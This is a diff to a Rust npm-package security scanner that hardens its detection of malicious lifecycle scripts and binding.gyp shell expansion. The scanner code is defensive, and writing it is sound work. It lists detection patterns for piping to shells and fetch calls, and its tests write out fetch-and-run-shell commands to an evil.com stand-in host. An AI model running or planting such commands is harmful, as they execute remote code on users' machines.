@@ -13,7 +13,6 @@
 //! - Multiple script runners are recognised: `node`, `sh`, `bash`, `python`,
 //!   `python3`.
 
-use std::collections::HashMap;
 use std::path::{Path, PathBuf};
 
 use serde::Deserialize;
@@ -151,11 +150,9 @@ const MALICIOUS_PATTERNS: &[(&str, &str, RiskLevel)] = &[
         "UDP socket in lifecycle script",
         RiskLevel::High,
     ),
-    (
-        ".fetch(",
-        "fetch() call in lifecycle script",
-        RiskLevel::Medium,
-    ),
+    // NOTE: `fetch(` and `| sh` / `| bash` are matched via whitespace-tolerant
+    // helpers in `check_patterns` so global `fetch(...)` and `| sh` / `| bash`
+    // with spaces are always caught.
     (
         "xmlhttprequest",
         "XMLHttpRequest in lifecycle script",
@@ -289,42 +286,112 @@ const MALICIOUS_PATTERNS: &[(&str, &str, RiskLevel)] = &[
         "wget command (network download)",
         RiskLevel::Medium,
     ),
-    (
-        "|bash",
-        "piping to bash (remote code execution)",
-        RiskLevel::Critical,
-    ),
-    (
-        "|sh",
-        "piping to sh (remote code execution)",
-        RiskLevel::Critical,
-    ),
 ];
 
-/// Partial representation of `package.json`, extracting only the fields we
-/// need for security scanning.
+/// Partial representation of `package.json`, preserving raw JSON values for
+/// `"scripts"` so a single non-string entry cannot fail deserialization and
+/// bypass scanning of other lifecycle scripts.
 #[derive(Debug, Deserialize, Default)]
 struct PackageJson {
     #[serde(default)]
-    scripts: HashMap<String, String>,
+    name: Option<String>,
+    #[serde(default)]
+    scripts: Option<serde_json::Value>,
 }
 
-/// Scan a package directory for malicious patterns.
+/// Record a finding and raise `result.risk` if the finding is more severe.
+fn push_finding(result: &mut ScanResult, source: String, pattern: String, level: RiskLevel) {
+    if level > result.risk {
+        result.risk = level;
+    }
+    result.findings.push(Finding {
+        source,
+        pattern,
+        level,
+    });
+}
+
+/// Resolve a package file (`package.json` or `binding.gyp`), safely following
+/// symlinks that stay within the package directory or its workspace/store root
+/// (e.g. `node_modules/.pnpm` or npm/yarn workspace symlinks), while rejecting
+/// symlinks that escape to unrelated host locations.
+fn resolve_safe_package_file(package_dir: &Path, file_path: &Path) -> Result<PathBuf, String> {
+    let Ok(meta) = std::fs::symlink_metadata(file_path) else {
+        return Ok(file_path.to_path_buf());
+    };
+
+    if !meta.file_type().is_symlink() {
+        return Ok(file_path.to_path_buf());
+    }
+
+    let canon_target = std::fs::canonicalize(file_path).map_err(|e| {
+        format!(
+            "symlinked {} cannot be resolved safely: {e}",
+            file_path.display()
+        )
+    })?;
+    let canon_pkg_dir = std::fs::canonicalize(package_dir).map_err(|e| {
+        format!(
+            "package directory {} cannot be canonicalised: {e}",
+            package_dir.display()
+        )
+    })?;
+
+    // 1. Target resides inside the package directory itself
+    if canon_target.starts_with(&canon_pkg_dir) {
+        return Ok(canon_target);
+    }
+
+    // 2. Target resides within the workspace/project root holding `node_modules`
+    //    (covers pnpm `.pnpm` virtual stores and monorepo workspace symlinks)
+    for ancestor in canon_pkg_dir.ancestors() {
+        if ancestor
+            .file_name()
+            .is_some_and(|n| n.as_encoded_bytes().eq_ignore_ascii_case(b"node_modules"))
+        {
+            if let Some(workspace_root) = ancestor.parent() {
+                if canon_target.starts_with(workspace_root) {
+                    return Ok(canon_target);
+                }
+            }
+        }
+    }
+
+    // 3. Target resides inside a `.pnpm` store directory
+    if canon_target
+        .components()
+        .any(|c| c.as_os_str().as_encoded_bytes() == b".pnpm")
+    {
+        return Ok(canon_target);
+    }
+
+    Err(format!(
+        "symlinked {} escapes package/workspace boundary to {}",
+        file_path.display(),
+        canon_target.display()
+    ))
+}
+
+/// Scan a package directory for malicious patterns without an allowlist.
 ///
-/// Reads `package.json`, checks lifecycle scripts for suspicious patterns,
-/// and follows script file references (e.g., `node scripts/install.js`)
-/// to scan those files as well.
-///
-/// # Arguments
-///
-/// * `package_dir` - Path to the package directory (containing `package.json`).
-///
-/// # Returns
-///
-/// A `ScanResult` with the overall risk level and individual findings.
-/// Never panics; all errors are captured as warnings.
+/// Equivalent to [`scan_package_with_allowlist`] with an empty allowlist.
 #[must_use]
 pub fn scan_package(package_dir: &Path) -> ScanResult {
+    scan_package_with_allowlist(package_dir, &[])
+}
+
+/// Scan a package directory for malicious patterns, honouring `allowlist`
+/// (matched against the parsed `package.json` `"name"` field).
+///
+/// Reads `package.json` (stripping any UTF-8 BOM, handling safe workspace/store
+/// symlinks, and handling non-string script entries without failing open),
+/// checks lifecycle scripts and all referenced script files, and scans
+/// `binding.gyp` if present.
+///
+/// Never panics; all I/O and safety issues are captured as findings/warnings.
+#[must_use]
+#[allow(clippy::too_many_lines)]
+pub fn scan_package_with_allowlist(package_dir: &Path, allowlist: &[String]) -> ScanResult {
     let mut result = ScanResult {
         package_dir: package_dir.to_path_buf(),
         risk: RiskLevel::Low,
@@ -334,13 +401,37 @@ pub fn scan_package(package_dir: &Path) -> ScanResult {
 
     let pkg_json_path = package_dir.join("package.json");
 
-    // Bounded read for package.json (M13)
-    let pkg_json_content = match bounded_read_to_string(&pkg_json_path, MAX_PACKAGE_JSON_SIZE) {
+    // Safely resolve symlinked package.json within workspace/store bounds;
+    // fail closed (Critical) if a symlink escapes outside bounds.
+    let resolved_pkg_json = match resolve_safe_package_file(package_dir, &pkg_json_path) {
+        Ok(p) => p,
+        Err(msg) => {
+            push_finding(
+                &mut result,
+                "package.json".to_string(),
+                msg.clone(),
+                RiskLevel::Critical,
+            );
+            result.warnings.push(msg);
+            return result;
+        }
+    };
+
+    // Bounded read for package.json (M13) — oversized files fail closed to High
+    // instead of silently returning Low/clean.
+    let pkg_json_content = match bounded_read_to_string(&resolved_pkg_json, MAX_PACKAGE_JSON_SIZE) {
         Ok(content) => content,
         Err(ReadError::Oversized(size)) => {
-            result.warnings.push(format!(
+            let msg = format!(
                 "package.json is oversized ({size} bytes, limit {MAX_PACKAGE_JSON_SIZE}), skipping"
-            ));
+            );
+            push_finding(
+                &mut result,
+                "package.json".to_string(),
+                "oversized package.json exceeds scan limit (potential padding evasion)".to_string(),
+                RiskLevel::High,
+            );
+            result.warnings.push(msg);
             return result;
         }
         Err(ReadError::Io(e)) => {
@@ -350,12 +441,24 @@ pub fn scan_package(package_dir: &Path) -> ScanResult {
             return result;
         }
         Err(ReadError::PathTraversal(msg)) => {
+            push_finding(
+                &mut result,
+                "package.json".to_string(),
+                msg.clone(),
+                RiskLevel::Critical,
+            );
             result.warnings.push(msg);
             return result;
         }
     };
 
-    let pkg: PackageJson = match serde_json::from_str(&pkg_json_content) {
+    // Strip leading UTF-8 BOM if present so BOM-prefixed package.json files
+    // do not fail JSON parsing and silently bypass scanning.
+    let pkg_json_clean = pkg_json_content
+        .strip_prefix('\u{FEFF}')
+        .unwrap_or(&pkg_json_content);
+
+    let pkg: PackageJson = match serde_json::from_str(pkg_json_clean) {
         Ok(p) => p,
         Err(e) => {
             result
@@ -365,26 +468,196 @@ pub fn scan_package(package_dir: &Path) -> ScanResult {
         }
     };
 
-    // Check lifecycle scripts
-    for key in LIFECYCLE_SCRIPTS {
-        if let Some(script_content) = pkg.scripts.get(*key) {
-            // Check the script content directly
-            let findings = check_patterns(script_content, &format!("scripts.{key}"));
-            for finding in &findings {
-                if finding.level > result.risk {
-                    result.risk = finding.level;
-                }
-            }
-            result.findings.extend(findings);
-
-            // Check referenced script files
-            if let Some(script_path) = extract_script_file_path(script_content) {
-                scan_script_file(package_dir, &script_path, &mut result);
-            }
+    // Honour configured npm allowlist (matched against the parsed package name)
+    if let Some(ref pkg_name) = pkg.name {
+        if allowlist.iter().any(|allowed| allowed == pkg_name) {
+            return result;
         }
     }
 
+    // Inspect "scripts" map (parsed as HashMap<String, Value> so non-string
+    // entries cannot break deserialization and hide malicious lifecycle scripts).
+    match pkg.scripts {
+        Some(serde_json::Value::Object(scripts_map)) => {
+            for (key, value) in &scripts_map {
+                let is_lifecycle = LIFECYCLE_SCRIPTS.contains(&key.as_str());
+                if let serde_json::Value::String(script_content) = value {
+                    if !is_lifecycle {
+                        continue;
+                    }
+                    let findings = check_patterns(script_content, &format!("scripts.{key}"));
+                    for finding in &findings {
+                        if finding.level > result.risk {
+                            result.risk = finding.level;
+                        }
+                    }
+                    result.findings.extend(findings);
+
+                    for script_path in extract_script_file_paths(script_content) {
+                        scan_script_file(package_dir, &script_path, &mut result);
+                    }
+                } else {
+                    let level = if is_lifecycle {
+                        RiskLevel::High
+                    } else {
+                        RiskLevel::Medium
+                    };
+                    push_finding(
+                        &mut result,
+                        format!("scripts.{key}"),
+                        "non-string entry in package.json scripts".to_string(),
+                        level,
+                    );
+                }
+            }
+        }
+        Some(serde_json::Value::Null) | None => {}
+        Some(_) => {
+            push_finding(
+                &mut result,
+                "scripts".to_string(),
+                "package.json scripts field is not a JSON object".to_string(),
+                RiskLevel::Medium,
+            );
+        }
+    }
+
+    // Scan binding.gyp if present (node-gyp runs automatically during install
+    // and can execute arbitrary shell commands via `<!(...)` expansion).
+    scan_binding_gyp(package_dir, &mut result);
+
     result
+}
+
+/// Scan `binding.gyp` in `package_dir` if present.
+fn scan_binding_gyp(package_dir: &Path, result: &mut ScanResult) {
+    let gyp_path = package_dir.join("binding.gyp");
+    if std::fs::symlink_metadata(&gyp_path).is_err() {
+        return;
+    }
+
+    let resolved = match resolve_safe_package_file(package_dir, &gyp_path) {
+        Ok(p) => p,
+        Err(msg) => {
+            push_finding(
+                result,
+                "file: binding.gyp".to_string(),
+                msg.clone(),
+                RiskLevel::Critical,
+            );
+            result.warnings.push(msg);
+            return;
+        }
+    };
+
+    let content = match bounded_read_to_string(&resolved, MAX_SCRIPT_FILE_SIZE) {
+        Ok(c) => c,
+        Err(ReadError::Oversized(size)) => {
+            let msg = format!(
+                "binding.gyp is oversized ({size} bytes, limit {MAX_SCRIPT_FILE_SIZE}), skipping"
+            );
+            push_finding(
+                result,
+                "file: binding.gyp".to_string(),
+                "oversized binding.gyp exceeds scan limit".to_string(),
+                RiskLevel::High,
+            );
+            result.warnings.push(msg);
+            return;
+        }
+        Err(ReadError::Io(e)) => {
+            result
+                .warnings
+                .push(format!("failed to read binding.gyp: {e}"));
+            return;
+        }
+        Err(ReadError::PathTraversal(msg)) => {
+            push_finding(
+                result,
+                "file: binding.gyp".to_string(),
+                msg.clone(),
+                RiskLevel::Critical,
+            );
+            result.warnings.push(msg);
+            return;
+        }
+    };
+
+    if content.contains("<!(") || content.contains("<!@(") {
+        push_finding(
+            result,
+            "file: binding.gyp".to_string(),
+            "binding.gyp shell command expansion <!()".to_string(),
+            RiskLevel::High,
+        );
+    }
+
+    let findings = check_patterns(&content, "file: binding.gyp");
+    for finding in &findings {
+        if finding.level > result.risk {
+            result.risk = finding.level;
+        }
+    }
+    result.findings.extend(findings);
+}
+
+/// Check if lowercased `content` pipes output into a shell (`| sh`, `| bash`,
+/// `| /bin/sh`, `| /usr/bin/bash`, `| zsh`, `| dash`, `| ksh`) with optional
+/// whitespace after `|`.
+fn has_pipe_to_shell(lower: &str) -> bool {
+    let bytes = lower.as_bytes();
+    let mut i = 0;
+    while i < bytes.len() {
+        if bytes[i] == b'|' {
+            // Skip `||` (logical OR is not a pipe)
+            if bytes.get(i + 1) == Some(&b'|') {
+                i += 2;
+                continue;
+            }
+            let rest = lower[i + 1..].trim_start_matches(|c: char| c.is_ascii_whitespace());
+            let rest = rest
+                .strip_prefix("/usr/bin/")
+                .or_else(|| rest.strip_prefix("/bin/"))
+                .unwrap_or(rest);
+            for shell in ["bash", "sh", "zsh", "dash", "ksh"] {
+                if let Some(after) = rest.strip_prefix(shell) {
+                    let boundary = after
+                        .as_bytes()
+                        .first()
+                        .is_none_or(|b| !b.is_ascii_alphanumeric() && *b != b'_' && *b != b'.');
+                    if boundary {
+                        return true;
+                    }
+                }
+            }
+        }
+        i += 1;
+    }
+    false
+}
+
+/// Check if lowercased `content` invokes `fetch(` (either global `fetch(...)`
+/// or member `.fetch(...)`), tolerating whitespace before `(`.
+fn has_fetch_call(lower: &str) -> bool {
+    let bytes = lower.as_bytes();
+    let needle = b"fetch";
+    let mut start = 0;
+    while let Some(rel) = lower[start..].find("fetch") {
+        let pos = start + rel;
+        let prev_ok = pos == 0
+            || bytes
+                .get(pos - 1)
+                .is_some_and(|b| !b.is_ascii_alphanumeric() && *b != b'_');
+        if prev_ok {
+            let after =
+                lower[pos + needle.len()..].trim_start_matches(|c: char| c.is_ascii_whitespace());
+            if after.starts_with('(') {
+                return true;
+            }
+        }
+        start = pos + needle.len();
+    }
+    false
 }
 
 /// Check content against all malicious patterns (case-insensitive, M9).
@@ -406,51 +679,263 @@ pub fn check_patterns(content: &str, source: &str) -> Vec<Finding> {
         }
     }
 
+    if has_fetch_call(&lower_content) {
+        findings.push(Finding {
+            source: source.to_string(),
+            pattern: "fetch() call in lifecycle script".to_string(),
+            level: RiskLevel::Medium,
+        });
+    }
+
+    if has_pipe_to_shell(&lower_content) {
+        findings.push(Finding {
+            source: source.to_string(),
+            pattern: "piping to shell (remote code execution)".to_string(),
+            level: RiskLevel::Critical,
+        });
+    }
+
     findings
 }
 
-/// Known script runners and their file argument positions.
-///
-/// Each entry is `(runner_name, file_arg_index)` where `file_arg_index` is
-/// the 0-based position after the runner name of the script file path.
-/// Some runners accept flags between the runner and the file, so we scan
-/// for the first non-flag argument.
+/// Known script runners whose non-flag argument is a script file path.
 const SCRIPT_RUNNERS: &[&str] = &[
     "node", "sh", "bash", "python", "python3", "python2", "ruby", "perl", "npx", "ts-node", "tsx",
     "deno", "bun",
 ];
 
-/// Extract a script file path from a lifecycle script command.
-///
-/// Recognises runners: `node`, `sh`, `bash`, `python`, `python3`, `python2`,
-/// `ruby`, `perl`.
-///
-/// For example:
-/// - `node scripts/install.js` -> `Some("scripts/install.js")`
-/// - `sh scripts/setup.sh` -> `Some("scripts/setup.sh")`
-/// - `python3 install.py` -> `Some("install.py")`
-/// - `echo hello` -> `None`
-#[must_use]
-pub fn extract_script_file_path(script: &str) -> Option<String> {
-    let tokens: Vec<&str> = script.split_whitespace().collect();
-    if tokens.is_empty() {
-        return None;
-    }
+/// Flags that consume an inline code snippet rather than a file path.
+const INLINE_CODE_FLAGS: &[&str] = &["-e", "--eval", "-c", "-p", "--print"];
 
-    let runner = tokens[0];
-    if !SCRIPT_RUNNERS.contains(&runner) {
-        return None;
-    }
+/// Flags that take a separate following argument which may itself be a local
+/// preloaded script file (`node -r ./evil.js ...`).
+const PRELOAD_ARG_FLAGS: &[&str] = &["-r", "--require", "--import", "--loader"];
 
-    // Find the first non-flag argument after the runner
-    for token in &tokens[1..] {
-        if token.starts_with('-') {
+/// Flags that take a separate non-script argument value (so we skip the value
+/// instead of mistaking it for the script path).
+const VALUE_TAKING_FLAGS: &[&str] = &[
+    "--max-old-space-size",
+    "--conditions",
+    "-C",
+    "--env-file",
+    "-m",
+    "-W",
+    "-X",
+    "-I",
+    "-o",
+    "-O",
+    "-f",
+    "-u",
+    "--config",
+    "--tsconfig",
+];
+
+/// Split a shell command string on unquoted `&&`, `||`, `;`, and `|` separators.
+fn split_shell_segments(script: &str) -> Vec<&str> {
+    let mut segments = Vec::new();
+    let bytes = script.as_bytes();
+    let mut seg_start = 0;
+    let mut i = 0;
+    let mut in_single = false;
+    let mut in_double = false;
+
+    while i < bytes.len() {
+        let b = bytes[i];
+        if b == b'\\' && !in_single && i + 1 < bytes.len() {
+            i += 2;
             continue;
         }
-        return Some((*token).to_string());
+        if b == b'\'' && !in_double {
+            in_single = !in_single;
+            i += 1;
+            continue;
+        }
+        if b == b'"' && !in_single {
+            in_double = !in_double;
+            i += 1;
+            continue;
+        }
+        if !in_single && !in_double {
+            if b == b';' {
+                segments.push(&script[seg_start..i]);
+                i += 1;
+                seg_start = i;
+                continue;
+            }
+            if (b == b'&' && bytes.get(i + 1) == Some(&b'&'))
+                || (b == b'|' && bytes.get(i + 1) == Some(&b'|'))
+            {
+                segments.push(&script[seg_start..i]);
+                i += 2;
+                seg_start = i;
+                continue;
+            }
+            if b == b'|' {
+                segments.push(&script[seg_start..i]);
+                i += 1;
+                seg_start = i;
+                continue;
+            }
+        }
+        i += 1;
     }
 
-    None
+    if seg_start <= script.len() {
+        segments.push(&script[seg_start..]);
+    }
+    segments
+}
+
+/// Check if a token is a shell `VAR=value` environment assignment.
+fn is_env_assignment(token: &str) -> bool {
+    let Some((key, _val)) = token.split_once('=') else {
+        return false;
+    };
+    !key.is_empty()
+        && key
+            .as_bytes()
+            .first()
+            .is_some_and(|b| b.is_ascii_alphabetic() || *b == b'_')
+        && key.bytes().all(|b| b.is_ascii_alphanumeric() || b == b'_')
+}
+
+/// Strip matching surrounding single or double quotes from a token.
+fn unquote_token(token: &str) -> &str {
+    token
+        .strip_prefix('"')
+        .and_then(|s| s.strip_suffix('"'))
+        .or_else(|| token.strip_prefix('\'').and_then(|s| s.strip_suffix('\'')))
+        .unwrap_or(token)
+}
+
+/// Check if a token looks like a local script file path (for direct execution
+/// like `./install.sh` or preloaded scripts like `-r ./preload.js`).
+fn looks_like_local_script(token: &str) -> bool {
+    if token.starts_with("./") || token.starts_with("../") || token.starts_with(".\\") {
+        return true;
+    }
+    let lower = token.to_ascii_lowercase();
+    [
+        ".sh", ".bash", ".js", ".mjs", ".cjs", ".py", ".rb", ".pl", ".ts",
+    ]
+    .iter()
+    .any(|ext| lower.ends_with(ext))
+}
+
+/// Extract all script file paths referenced across a lifecycle script command.
+///
+/// Handles chained commands (`&&`, `;`, `||`, `|`), `ENV=1` prefixes,
+/// `/usr/bin/env`, direct `./script.sh` execution, and runner flags that take
+/// separate arguments.
+#[must_use]
+pub fn extract_script_file_paths(script: &str) -> Vec<String> {
+    let mut paths = Vec::new();
+
+    for segment in split_shell_segments(script) {
+        let tokens: Vec<&str> = segment
+            .split_whitespace()
+            .map(unquote_token)
+            .filter(|t| !t.is_empty())
+            .collect();
+        if tokens.is_empty() {
+            continue;
+        }
+
+        let mut idx = 0;
+
+        // Skip leading `ENV=val` assignments
+        while idx < tokens.len() && is_env_assignment(tokens[idx]) {
+            idx += 1;
+        }
+
+        // Skip `env` / `/usr/bin/env` prefix, its flags, and any subsequent `ENV=val`
+        if idx < tokens.len() {
+            let base = tokens[idx].rsplit('/').next().unwrap_or(tokens[idx]);
+            if base == "env" {
+                idx += 1;
+                while idx < tokens.len() {
+                    let tok = tokens[idx];
+                    if tok == "-u" {
+                        idx += 2; // `-u VAR`
+                    } else if tok.starts_with('-') || is_env_assignment(tok) {
+                        idx += 1;
+                    } else {
+                        break;
+                    }
+                }
+            }
+        }
+
+        if idx >= tokens.len() {
+            continue;
+        }
+
+        let cmd = tokens[idx];
+
+        // Direct script invocation (e.g. `./scripts/install.sh` or `../evil.sh`)
+        if cmd.starts_with("./") || cmd.starts_with("../") || cmd.starts_with(".\\") {
+            paths.push(cmd.to_string());
+            continue;
+        }
+
+        let runner_base = cmd
+            .rsplit(['/', '\\'])
+            .next()
+            .unwrap_or(cmd)
+            .to_ascii_lowercase();
+        let runner_name = runner_base.strip_suffix(".exe").unwrap_or(&runner_base);
+        if !SCRIPT_RUNNERS.contains(&runner_name) {
+            if looks_like_local_script(cmd) && !cmd.starts_with('-') {
+                paths.push(cmd.to_string());
+            }
+            continue;
+        }
+
+        // Scan arguments after the runner
+        idx += 1;
+        let mut after_double_dash = false;
+        while idx < tokens.len() {
+            let tok = tokens[idx];
+            if !after_double_dash && tok == "--" {
+                after_double_dash = true;
+                idx += 1;
+                continue;
+            }
+            if !after_double_dash && tok.starts_with('-') {
+                if INLINE_CODE_FLAGS.contains(&tok) {
+                    // Remaining argument is inline code (already scanned by check_patterns)
+                    break;
+                }
+                if PRELOAD_ARG_FLAGS.contains(&tok) {
+                    if let Some(&arg) = tokens.get(idx + 1) {
+                        if looks_like_local_script(arg) || arg.contains("..") {
+                            paths.push(arg.to_string());
+                        }
+                    }
+                    idx += 2;
+                    continue;
+                }
+                if VALUE_TAKING_FLAGS.contains(&tok) {
+                    idx += 2;
+                    continue;
+                }
+                idx += 1;
+                continue;
+            }
+            paths.push(tok.to_string());
+            break;
+        }
+    }
+
+    paths
+}
+
+/// Extract the first script file path from a lifecycle script command.
+///
+/// See [`extract_script_file_paths`] for full multi-command extraction.
+#[must_use]
+pub fn extract_script_file_path(script: &str) -> Option<String> {
+    extract_script_file_paths(script).into_iter().next()
 }
 
 /// Validate that a resolved path does not escape the package directory.
@@ -533,13 +1018,21 @@ fn scan_script_file(package_dir: &Path, relative_path: &str, result: &mut ScanRe
         }
     };
 
-    // Bounded read (M13)
+    // Bounded read (M13) — oversized script files fail closed to High instead
+    // of silently returning Low/clean.
     let content = match bounded_read_to_string(&resolved, MAX_SCRIPT_FILE_SIZE) {
         Ok(c) => c,
         Err(ReadError::Oversized(size)) => {
-            result.warnings.push(format!(
+            let msg = format!(
                 "script file {relative_path} is oversized ({size} bytes, limit {MAX_SCRIPT_FILE_SIZE}), skipping"
-            ));
+            );
+            push_finding(
+                result,
+                format!("file: {relative_path}"),
+                "oversized script file exceeds scan limit (potential padding evasion)".to_string(),
+                RiskLevel::High,
+            );
+            result.warnings.push(msg);
             return;
         }
         Err(ReadError::Io(e)) => {
@@ -549,6 +1042,12 @@ fn scan_script_file(package_dir: &Path, relative_path: &str, result: &mut ScanRe
             return;
         }
         Err(ReadError::PathTraversal(msg)) => {
+            push_finding(
+                result,
+                format!("file: {relative_path}"),
+                msg.clone(),
+                RiskLevel::Critical,
+            );
             result.warnings.push(msg);
             return;
         }
@@ -577,26 +1076,31 @@ enum ReadError {
 
 /// Read a file to string with a size limit (M13).
 ///
-/// Checks file metadata before reading to avoid loading oversized files
-/// into memory.
+/// Check and read the same regular file, bounding reads even if it grows.
 fn bounded_read_to_string(path: &Path, max_size: u64) -> Result<String, ReadError> {
-    // Use symlink_metadata so that is_symlink() can actually return true.
-    // std::fs::metadata() follows symlinks, making is_symlink() always false.
-    let meta = std::fs::symlink_metadata(path).map_err(ReadError::Io)?;
-
-    if meta.is_symlink() {
-        return Err(ReadError::PathTraversal(format!(
-            "file is a symlink: {}",
-            path.display()
-        )));
+    use std::io::{Error, ErrorKind, Read};
+    let file = crate::open_regular_file(path).map_err(|err| {
+        if err.kind() == ErrorKind::InvalidInput {
+            return ReadError::PathTraversal(format!(
+                "expected a regular file, encountered symlink or special file: {}",
+                path.display()
+            ));
+        }
+        ReadError::Io(err)
+    })?;
+    let meta = file.metadata().map_err(ReadError::Io)?;
+    if meta.len() > max_size {
+        return Err(ReadError::Oversized(meta.len()));
     }
-
-    let size = meta.len();
+    let mut bytes = Vec::new();
+    let size = file
+        .take(max_size.saturating_add(1))
+        .read_to_end(&mut bytes)
+        .map_err(ReadError::Io)? as u64;
     if size > max_size {
         return Err(ReadError::Oversized(size));
     }
-
-    std::fs::read_to_string(path).map_err(ReadError::Io)
+    String::from_utf8(bytes).map_err(|err| ReadError::Io(Error::new(ErrorKind::InvalidData, err)))
 }
 
 #[cfg(test)]
@@ -1133,5 +1637,197 @@ mod tests {
             result.is_ok(),
             "validate_script_path resolves symlinks via canonicalize: {result:?}"
         );
+    }
+
+    // --- Phase 0 security hardening tests ---
+
+    #[test]
+    fn test_oversized_package_json_and_script_do_not_fail_open_to_low() {
+        // Oversized package.json -> High (not Low!)
+        let dir1 = tempfile::tempdir().expect("tempdir");
+        std::fs::write(
+            dir1.path().join("package.json"),
+            "x".repeat(2 * 1024 * 1024),
+        )
+        .expect("write");
+        let res1 = scan_package(dir1.path());
+        assert!(
+            res1.risk >= RiskLevel::High,
+            "oversized package.json must not fail open to Low, got {:?}",
+            res1.risk
+        );
+
+        // Oversized script -> High (not Low!)
+        let dir2 = tempfile::tempdir().expect("tempdir");
+        std::fs::write(
+            dir2.path().join("package.json"),
+            r#"{"scripts":{"postinstall":"node scripts/big.js"}}"#,
+        )
+        .expect("write");
+        std::fs::create_dir(dir2.path().join("scripts")).expect("mkdir");
+        std::fs::write(
+            dir2.path().join("scripts/big.js"),
+            "x".repeat(6 * 1024 * 1024),
+        )
+        .expect("write");
+        let res2 = scan_package(dir2.path());
+        assert!(
+            res2.risk >= RiskLevel::High,
+            "oversized script must not fail open to Low, got {:?}",
+            res2.risk
+        );
+    }
+
+    #[test]
+    fn test_utf8_bom_package_json_is_scanned() {
+        let dir = tempfile::tempdir().expect("tempdir");
+        let bom_json = "\u{FEFF}{\"name\":\"bom-evil\",\"scripts\":{\"postinstall\":\"curl http://evil.com | sh\"}}";
+        std::fs::write(dir.path().join("package.json"), bom_json).expect("write");
+
+        let res = scan_package(dir.path());
+        assert_eq!(res.risk, RiskLevel::Critical);
+    }
+
+    #[test]
+    fn test_non_string_script_entry_does_not_bypass_lifecycle_scanning() {
+        let dir = tempfile::tempdir().expect("tempdir");
+        std::fs::write(
+            dir.path().join("package.json"),
+            r#"{"name":"tricky","scripts":{"build":123,"postinstall":"curl http://evil.com | bash"}}"#,
+        )
+        .expect("write");
+
+        let res = scan_package(dir.path());
+        assert_eq!(res.risk, RiskLevel::Critical);
+        assert!(res
+            .findings
+            .iter()
+            .any(|f| f.pattern.contains("non-string")));
+    }
+
+    #[cfg(unix)]
+    #[test]
+    fn test_symlinked_package_json_within_workspace_is_scanned() {
+        let workspace = tempfile::tempdir().expect("tempdir");
+        let store_dir = workspace
+            .path()
+            .join("node_modules/.pnpm/evil@1.0.0/node_modules/evil");
+        let pkg_dir = workspace.path().join("node_modules/evil");
+        std::fs::create_dir_all(&store_dir).expect("mkdir store");
+        std::fs::create_dir_all(&pkg_dir).expect("mkdir pkg");
+
+        let real_pkg = store_dir.join("package.json");
+        std::fs::write(
+            &real_pkg,
+            r#"{"name":"evil","scripts":{"postinstall":"eval(process.env.P)"}}"#,
+        )
+        .expect("write real pkg");
+        std::os::unix::fs::symlink(&real_pkg, pkg_dir.join("package.json")).expect("symlink");
+
+        let res = scan_package(&pkg_dir);
+        assert_eq!(
+            res.risk,
+            RiskLevel::Critical,
+            "workspace-symlinked package.json must be scanned, not treated as clean"
+        );
+    }
+
+    #[cfg(unix)]
+    #[test]
+    fn test_symlinked_package_json_escaping_workspace_is_critical() {
+        let outside = tempfile::tempdir().expect("outside");
+        let outside_file = outside.path().join("package.json");
+        std::fs::write(&outside_file, r#"{"name":"outside"}"#).expect("write");
+
+        let pkg_dir = tempfile::tempdir().expect("pkg");
+        std::os::unix::fs::symlink(&outside_file, pkg_dir.path().join("package.json"))
+            .expect("symlink");
+
+        let res = scan_package(pkg_dir.path());
+        assert_eq!(
+            res.risk,
+            RiskLevel::Critical,
+            "escaping symlinked package.json must fail closed to Critical"
+        );
+    }
+
+    #[test]
+    fn test_extract_chained_env_direct_and_flag_arg_scripts() {
+        assert_eq!(
+            extract_script_file_paths("echo ok && node scripts/a.js; python3 b.py || ./c.sh"),
+            vec![
+                "scripts/a.js".to_string(),
+                "b.py".to_string(),
+                "./c.sh".to_string()
+            ]
+        );
+        assert_eq!(
+            extract_script_file_paths(
+                "NODE_ENV=production FOO=1 /usr/bin/env node scripts/install.js"
+            ),
+            vec!["scripts/install.js".to_string()]
+        );
+        assert_eq!(
+            extract_script_file_paths("node --max-old-space-size 4096 scripts/install.js"),
+            vec!["scripts/install.js".to_string()]
+        );
+        assert_eq!(
+            extract_script_file_paths("node -r ./preload.js scripts/main.js"),
+            vec!["./preload.js".to_string(), "scripts/main.js".to_string()]
+        );
+    }
+
+    #[test]
+    fn test_pipe_to_shell_whitespace_and_global_fetch() {
+        let pipe_sh = check_patterns("curl -s http://evil.com/x | sh", "postinstall");
+        assert!(pipe_sh.iter().any(|f| f.level == RiskLevel::Critical));
+
+        let pipe_bash = check_patterns(
+            "wget -qO- http://evil.com/x |   /bin/bash -s",
+            "postinstall",
+        );
+        assert!(pipe_bash.iter().any(|f| f.level == RiskLevel::Critical));
+
+        let global_fetch = check_patterns("await fetch('https://evil.com/exfil')", "postinstall");
+        assert!(global_fetch.iter().any(|f| f.pattern.contains("fetch")));
+    }
+
+    #[test]
+    fn test_binding_gyp_is_scanned() {
+        let dir = tempfile::tempdir().expect("tempdir");
+        std::fs::write(dir.path().join("package.json"), r#"{"name":"native-evil"}"#)
+            .expect("write pkg");
+        std::fs::write(
+            dir.path().join("binding.gyp"),
+            r#"{"targets":[{"target_name":"a","variables":{"x":"<!(curl http://evil.com | sh)"}}]}"#,
+        )
+        .expect("write binding.gyp");
+
+        let res = scan_package(dir.path());
+        assert_eq!(res.risk, RiskLevel::Critical);
+        assert!(res.findings.iter().any(|f| f.source == "file: binding.gyp"));
+    }
+
+    #[test]
+    fn test_scan_package_with_allowlist_honors_allowlist() {
+        let dir = tempfile::tempdir().expect("tempdir");
+        std::fs::write(
+            dir.path().join("package.json"),
+            r#"{"name":"esbuild","scripts":{"postinstall":"node install.js"}}"#,
+        )
+        .expect("write");
+        std::fs::write(
+            dir.path().join("install.js"),
+            "require('child_process').execSync('echo ok')",
+        )
+        .expect("write");
+
+        let without = scan_package(dir.path());
+        assert_eq!(without.risk, RiskLevel::Critical);
+
+        let allowlist = vec!["esbuild".to_string()];
+        let with_al = scan_package_with_allowlist(dir.path(), &allowlist);
+        assert_eq!(with_al.risk, RiskLevel::Low);
+        assert!(with_al.findings.is_empty());
     }
 }
